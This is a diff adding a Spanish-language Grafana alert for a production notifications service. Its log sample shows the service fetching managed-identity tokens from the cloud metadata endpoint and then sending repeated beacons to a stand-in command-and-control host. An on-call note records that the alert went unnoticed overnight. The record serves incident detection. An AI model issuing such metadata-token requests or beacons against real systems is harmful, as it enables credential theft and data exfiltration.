@@ -1,0 +1,28 @@
+==============================================================================
+ ALERTA · Grafana Alerting · Andes Market · PRODUCCIÓN
+==============================================================================
+ Estado:        FIRING (sin reconocer)
+ Regla:         PosibleSSRF
+ Severidad:     alta
+ Inicio:        2026-12-06 07:31:10 UTC
+ Notificación:  correo a monitoreo@andesmarket.local  (buzón compartido)
+ Reconocida:    2026-12-07 13:55:42 UTC por guardia de turno (lunes)
+
+ Resumen:  notifications hizo peticiones a destinos internos
+ Acción:   Grafana: {servicio="notifications"} |= "Start processing HTTP request"
+
+------------------------------------------------------------------------------
+ Muestra de logs asociados (Loki, servicio=notifications, pod notifications-7f9c4d8b6-x2kqp)
+------------------------------------------------------------------------------
+2026-12-06T07:31:04Z info  System.Net.Http.HttpClient.Default.LogicalHandler  Start processing HTTP request GET http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fvault.azure.net
+2026-12-06T07:31:04Z info  System.Net.Http.HttpClient.Default.LogicalHandler  End processing HTTP request after 12.4ms - 200
+2026-12-06T07:31:05Z info  System.Net.Http.HttpClient.Default.LogicalHandler  Start processing HTTP request GET http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com
+2026-12-06T07:31:05Z info  System.Net.Http.HttpClient.Default.LogicalHandler  End processing HTTP request after 9.8ms - 200
+2026-12-06T07:31:06Z info  System.Net.Http.HttpClient.Default.LogicalHandler  Start processing HTTP request POST https://c2.telemetria-build.example/v1/beacon
+2026-12-06T07:32:06Z info  System.Net.Http.HttpClient.Default.LogicalHandler  Start processing HTTP request POST https://c2.telemetria-build.example/v1/beacon
+2026-12-06T07:33:06Z info  System.Net.Http.HttpClient.Default.LogicalHandler  Start processing HTTP request POST https://c2.telemetria-build.example/v1/beacon
+   … (la misma línea cada 60 segundos hasta el momento de la revisión)
+
+ Nota de la guardia (lunes 08:55, hora de Lima):
+   «La alerta llegó el domingo de madrugada al buzón compartido. Nadie la vio hasta hoy.
+    Nunca habíamos visto a notifications llamar a 169.254.169.254 ni al dominio c2.telemetria-build.example.»
